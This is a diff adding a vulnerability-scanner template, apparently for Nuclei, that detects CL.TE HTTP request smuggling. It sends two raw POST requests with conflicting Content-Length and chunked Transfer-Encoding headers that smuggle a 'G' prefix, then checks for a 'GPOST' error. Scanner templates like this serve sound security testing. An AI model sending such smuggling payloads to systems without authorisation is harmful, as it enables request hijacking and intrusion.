@@ -1,0 +1,56 @@
+id: cl-te-http-smuggling
+info:
+  name: Basic CL.TE - HTTP request smuggling
+  severity: low
+  tags:
+  - cl-te
+  - smuggling
+  - vuln
+requests:
+- raw:
+  - 'POST / HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Connection: keep-alive
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Content-Length: 6
+
+    Transfer-Encoding: chunked
+
+
+    0
+
+
+    G
+
+
+    '
+  - 'POST / HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Connection: keep-alive
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Content-Length: 6
+
+    Transfer-Encoding: chunked
+
+
+    0
+
+
+    G
+
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body_2, "Unrecognized method GPOST")
+    condition: and
